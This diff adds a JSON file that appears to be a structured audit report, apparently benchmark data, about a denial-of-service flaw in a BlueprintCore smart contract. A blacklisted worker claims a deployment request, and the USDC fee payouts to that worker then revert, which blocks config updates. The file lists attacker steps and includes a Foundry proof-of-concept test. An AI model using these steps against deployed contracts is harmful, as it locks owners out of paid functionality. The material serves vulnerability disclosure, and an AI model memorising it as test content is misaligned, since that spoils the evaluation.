@@ -1,0 +1,54 @@
+{
+ "report_id": "9120",
+ "claimed_severity": "High",
+ "title": "Blacklisted worker permanently bricks agent config updates via USDC fee payout in updateWorkerDeploymentConfig",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "payWithERC20",
+  "submitDeploymentRequest",
+  "setWorkerPublicKey",
+  "addPaymentAddress",
+  "setUpdateCreateAgentTokenCost",
+  "createAgentWithToken"
+ ],
+ "preconditions": [
+  "USDC (or another blacklistable token) is added as a payment address via addPaymentAddress",
+  "A non-zero UPDATE_AGENT_OP cost is configured for that token via setUpdateCreateAgentTokenCost",
+  "A user has created an agent/request in Status.Issued and approved the Blueprint proxy to spend the payment token",
+  "A worker has picked up the request via submitDeploymentRequest, setting deployWorkerAddr to that worker",
+  "The worker address is blacklisted on the payment token (e.g. Circle freeze/sanctions), and the owner still holds the token balance/allowance"
+ ],
+ "attacker_capabilities": [
+  "any EOA can register as a worker via setWorkerPublicKey with no vetting",
+  "any EOA can call submitDeploymentRequest to claim an open deployment request",
+  "attacker can use an already-blacklisted address since submitDeploymentRequest performs no token interaction",
+  "attacker may front-run or simply pick up an open request"
+ ],
+ "attack_steps": [
+  "Attacker registers as a worker with setWorkerPublicKey()",
+  "Attacker calls submitDeploymentRequest(projectId, requestID) to become deployWorkerAddr for the request",
+  "Attacker's address is blacklisted on USDC (either pre-existing or via Circle freeze)",
+  "Deployment owner calls updateWorkerDeploymentConfig(USDC, projectId, requestID, newConfig)",
+  "payWithERC20 executes token.safeTransferFrom(user, attacker, cost), which reverts in USDC's blacklist check",
+  "The whole updateWorkerDeploymentConfig transaction reverts, so the config can never be updated for that requestID"
+ ],
+ "claimed_impact": "A blacklisted worker permanently blocks updateWorkerDeploymentConfig for any request they picked up, because the UPDATE_AGENT_OP fee is sent directly to the worker and the token transfer reverts; the owner is denied the paid update functionality and the agent stays on a stale config.",
+ "impact_type": "dos",
+ "has_coded_poc": true,
+ "coded_poc": "contract BlacklistUSDC is MockERC20 {\n    mapping(address => bool) public blacklisted;\n    function blacklist(address a) public { blacklisted[a] = true; }\n    function safeTransferFrom(address s, address r, uint256 a) public override returns (bool) {\n        require(!blacklisted[s] && !blacklisted[r], \"USDC: blacklisted\");\n        return super.safeTransferFrom(s, r, a);\n    }\n}\n\nfunction test_BlacklistedWorker_BricksUpdateConfig() public {\n    BlacklistUSDC usdc = new BlacklistUSDC();\n    blueprint.addPaymentAddress(address(usdc));\n    blueprint.setCreateAgentTokenCost(address(usdc), 10e6);\n    blueprint.setUpdateCreateAgentTokenCost(address(usdc), 5e6);\n\n    usdc.mint(alice, 100e6);\n    vm.prank(alice);\n    usdc.approve(address(blueprint), type(uint256).max);\n\n    vm.prank(alice);\n    bytes32 rid = blueprint.createAgentWithToken(projectId, \"proposal\", dummyAddress, \"https://server\", address(usdc));\n\n    // attacker worker picks up the request\n    vm.prank(attacker);\n    blueprint.submitDeploymentRequest(projectId, rid);\n\n    // Circle freezes the attacker\n    usdc.blacklist(attacker);\n\n    // alice can no longer update her agent config\n    vm.prank(alice);\n    vm.expectRevert(\"USDC: blacklisted\");\n    blueprint.updateWorkerDeploymentConfig(address(usdc), projectId, rid, \"newConfig\");\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgentWithToken",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "setWorkerPublicKey",
+  "submitDeploymentRequest",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon"
+ ]
+}
